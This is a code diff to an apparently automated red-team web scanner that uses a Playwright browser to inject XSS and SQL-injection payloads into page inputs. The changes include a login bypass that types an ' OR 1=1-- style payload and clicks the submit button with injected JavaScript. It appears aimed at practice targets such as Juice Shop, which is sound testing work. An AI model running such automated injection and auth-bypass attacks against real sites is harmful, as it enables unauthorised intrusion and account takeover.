@@ -193,8 +193,10 @@ class RedTeamOrchestrator:
                         self.confirmed_vulns.append(result)
                         rprint(
                             f"    [bold red]🚨 CONFIRMED [{result.severity}]:"
-                            f" {result.cwe_id} at {result.endpoint}[/bold red]"
+                            f" {result.cwe_id} at {result.endpoint}"
+                            f" (field: {result.field_changed!r})[/bold red]"
                         )
+                        rprint(f"    Evidence: {result.evidence[:150]}…")
                     else:
                         rprint(f"    [dim]✗ XSS not reflected — {label or ref}[/dim]")
 
@@ -203,8 +205,10 @@ class RedTeamOrchestrator:
                         self.confirmed_vulns.append(result)
                         rprint(
                             f"    [bold red]🚨 CONFIRMED [{result.severity}]:"
-                            f" {result.cwe_id} at {result.endpoint}[/bold red]"
+                            f" {result.cwe_id} at {result.endpoint}"
+                            f" (field: {result.field_changed!r})[/bold red]"
                         )
+                        rprint(f"    Evidence: {result.evidence[:150]}…")
                     else:
                         rprint(f"    [dim]✗ No SQL error signature — {label or ref}[/dim]")
 
@@ -227,8 +231,10 @@ class RedTeamOrchestrator:
                         self.confirmed_vulns.append(result)
                         rprint(
                             f"    [bold red]🚨 CONFIRMED [{result.severity}]:"
-                            f" {result.cwe_id} at {result.endpoint}[/bold red]"
+                            f" {result.cwe_id} at {result.endpoint}"
+                            f" (field: {result.field_changed!r})[/bold red]"
                         )
+                        rprint(f"    Evidence: {result.evidence[:150]}…")
                     else:
                         rprint(
                             f"    [dim]✗ Auth bypass failed — "
@@ -349,15 +355,67 @@ class RedTeamOrchestrator:
     # state — Phase 4 only ever reads explorer.page_inputs, never writes
     # back to it, so it can't disturb Phase 1-3's already-working behaviour.
 
+    @staticmethod
+    async def _reveal_if_unlabeled(
+        browser: PlaywrightMCPClient, ref: str, label: str,
+    ) -> None:
+        """
+        An empty/missing label usually means this candidate was caught in
+        a collapsed/toggled state (e.g. a search icon before it's been
+        clicked into an open text box) rather than a genuinely untestable
+        element — clicking it once is often exactly what a real user
+        would do first anyway, and is often enough to trigger whatever
+        JS reveals the real input. Safe either way: if this ref isn't
+        actually that kind of control, the click just no-ops or the
+        subsequent type_text() fails and gets caught by the caller's own
+        try/except — functionally identical to this candidate never
+        having been tested at all, which is what happened before this
+        existed. Deliberately not Juice-Shop-specific (no hardcoded
+        "Open search" label match) — collapsed/toggle-revealed inputs
+        are a generic UI pattern, not something unique to this target.
+        """
+        if label:
+            return
+        try:
+            await browser.click(ref, "")
+            await browser.wait_for_load(timeout_ms=1000)
+        except Exception as exc:
+            logger.debug("Reveal-click failed for ref=%s: %s", ref, exc)
+
+    @staticmethod
+    def _find_live_ref(snapshot: str, label: str, fallback_ref: str = "") -> str:
+        """Find the fresh accessibility ref for a label in the current page snapshot."""
+        if not label:
+            return fallback_ref
+        import re
+        # Pattern 1: "label" ... [ref=eXX]
+        m = re.search(rf'"{re.escape(label)}"[^\[\n]*\[ref=([a-zA-Z0-9_-]+)\]', snapshot, re.I)
+        if m:
+            return m.group(1)
+        # Pattern 2: [ref=eXX] ... "label"
+        m = re.search(rf'\[ref=([a-zA-Z0-9_-]+)\][^\n]*"{re.escape(label)}"', snapshot, re.I)
+        if m:
+            return m.group(1)
+        # Pattern 3: line substring
+        for line in snapshot.splitlines():
+            if label.lower() in line.lower():
+                m = re.search(r'\[ref=([a-zA-Z0-9_-]+)\]', line)
+                if m:
+                    return m.group(1)
+        return fallback_ref
+
     async def _test_xss(
         self, browser: PlaywrightMCPClient, page_url: str, ref: str, label: str,
     ) -> Optional[Vulnerability]:
         try:
             await browser.navigate(page_url)
             await browser.wait_for_load()
+            snapshot = await browser.snapshot()
+            live_ref = self._find_live_ref(snapshot, label, ref)
+            await self._reveal_if_unlabeled(browser, live_ref, label)
 
             payload, marker = make_xss_payload()
-            await browser.type_text(ref, payload, label, submit=True)
+            await browser.type_text(live_ref, payload, label, submit=True)
             await browser.wait_for_load(timeout_ms=2000)
 
             if not await check_xss_reflected(browser, marker):
@@ -397,8 +455,11 @@ class RedTeamOrchestrator:
         try:
             await browser.navigate(page_url)
             await browser.wait_for_load()
+            snapshot = await browser.snapshot()
+            live_ref = self._find_live_ref(snapshot, label, ref)
+            await self._reveal_if_unlabeled(browser, live_ref, label)
 
-            await browser.type_text(ref, SQLI_ERROR_PROBE_PAYLOAD, label, submit=True)
+            await browser.type_text(live_ref, SQLI_ERROR_PROBE_PAYLOAD, label, submit=True)
             await browser.wait_for_load(timeout_ms=2000)
 
             network_requests = await browser.get_network_requests()
@@ -440,23 +501,40 @@ class RedTeamOrchestrator:
         try:
             await browser.navigate(page_url)
             await browser.wait_for_load()
+            snapshot = await browser.snapshot()
 
-            # Fill a dummy password alongside the payload where one exists:
-            # the classic ' OR 1=1-- bypass only works because it comments
-            # out the rest of the WHERE clause, so a password field left
-            # empty could fail client-side validation before the request
-            # ever fires at all, for reasons unrelated to the actual check.
-            if password_field and password_field.get("ref"):
+            live_login_ref = self._find_live_ref(snapshot, login_field.get("label", ""), login_field.get("ref", ""))
+            live_password_ref = None
+            if password_field:
+                live_password_ref = self._find_live_ref(snapshot, password_field.get("label", ""), password_field.get("ref", ""))
+
+            # Fill a dummy password alongside the payload where one exists
+            if live_password_ref:
                 await browser.type_text(
-                    password_field["ref"], "irrelevant-value",
+                    live_password_ref, "irrelevant-value",
                     password_field.get("label", ""),
                 )
 
             await browser.type_text(
-                login_field["ref"], SQLI_AUTH_BYPASS_PAYLOAD,
+                live_login_ref, SQLI_AUTH_BYPASS_PAYLOAD,
                 login_field.get("label", ""), submit=True,
             )
-            await browser.wait_for_load(timeout_ms=2000)
+            # In Angular Material, pressing Enter in an input field does not reliably submit
+            # reactive forms; find and click the login submit button directly.
+            await browser.evaluate_js("""
+                (() => {
+                    const btn = document.querySelector('#loginButton') ||
+                                document.querySelector('button[type="submit"]') ||
+                                document.querySelector('button[aria-label="Login"]') ||
+                                document.querySelector('button[aria-label*="log in"]');
+                    if (btn) {
+                        btn.click();
+                        return true;
+                    }
+                    return false;
+                })()
+            """)
+            await browser.wait_for_load(timeout_ms=3000)
 
             network_requests = await browser.get_network_requests()
             hit = check_auth_bypass_success(network_requests)
